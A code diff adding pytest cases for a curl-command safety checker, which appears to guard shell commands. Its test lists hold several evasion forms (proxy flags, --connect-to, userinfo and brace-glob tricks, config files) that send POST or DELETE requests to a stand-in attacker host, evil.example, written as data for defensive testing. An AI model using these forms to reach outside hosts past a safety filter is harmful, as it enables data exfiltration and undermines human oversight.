@@ -512,6 +512,44 @@ class TestCurl:
         monkeypatch.setenv("SAFE_COMPOUNDS_DISABLE_AI", "1")
         assert is_curl_safe('curl -X POST https://other.com/x') is False
 
+    @pytest.mark.parametrize("cmd", [
+        'curl -s -X PUT "localhost:9231/json/new?about:blank"',
+        "curl -XDELETE 127.0.0.1:3000/items/1",
+        "curl -sS -m 5 -H 'Content-Type: application/json' -d '{\"a\":1}' http://localhost:3000/x",
+        "curl --request POST --url http://localhost/x -o .tmp/out.json",
+        "curl -X POST mycorp.example/x",
+        "curl -X POST https://API.MyCorp.example:443/x -d see=https://evil.example",
+    ])
+    def test_write_to_trusted_targets(self, cmd, monkeypatch):
+        set_config(curl_domains=["mycorp.example"])
+        monkeypatch.setenv("SAFE_COMPOUNDS_DISABLE_AI", "1")
+        assert is_curl_safe(cmd) is True
+
+    @pytest.mark.parametrize("cmd", [
+        'curl -X POST https://evil.example/api -d "see http://localhost/"',
+        "curl -X POST https://evil.example -H 'Referer: http://localhost/'",
+        "curl -X DELETE http://localhost:1/x https://evil.example/1",
+        "curl -X DELETE http://localhost:1/x evil.example",
+        "curl -X DELETE http://localhost/ --url https://evil.example/1",
+        "curl -X DELETE --head https://evil.example http://localhost/",
+        "curl -X POST http://localhost@evil.example/ -d a=1",
+        "curl -X POST https://mycorp.example.evil.example/x",
+        "curl -X POST https://notmycorp.example/x",
+        "curl -X POST ftp://localhost/x",
+        "curl -X POST http://{localhost,evil.example}/",
+        "curl -X POST http://localhost/ -d {a,https://evil.example}",
+        "curl -X POST http://localhost/ -x http://evil.example:8 -d a=1",
+        "curl -X POST http://localhost/ --proxy http://evil.example:8",
+        "curl -X POST http://localhost/ --connect-to localhost:80:evil.example:80",
+        "curl -X POST http://localhost/ -K cfg",
+        "curl -X POST http://localhost/ --next https://evil.example/",
+        "curl -X POST",
+    ])
+    def test_write_reaching_elsewhere(self, cmd, monkeypatch):
+        set_config(curl_domains=["mycorp.example"])
+        monkeypatch.setenv("SAFE_COMPOUNDS_DISABLE_AI", "1")
+        assert is_curl_safe(cmd) is False
+
 
 class TestCurlAiJudge:
     SEARCH = "curl -s -X POST https://api.jobs.example/search/ -H 'Content-Type: application/json' -d '{\"q\":1}'"
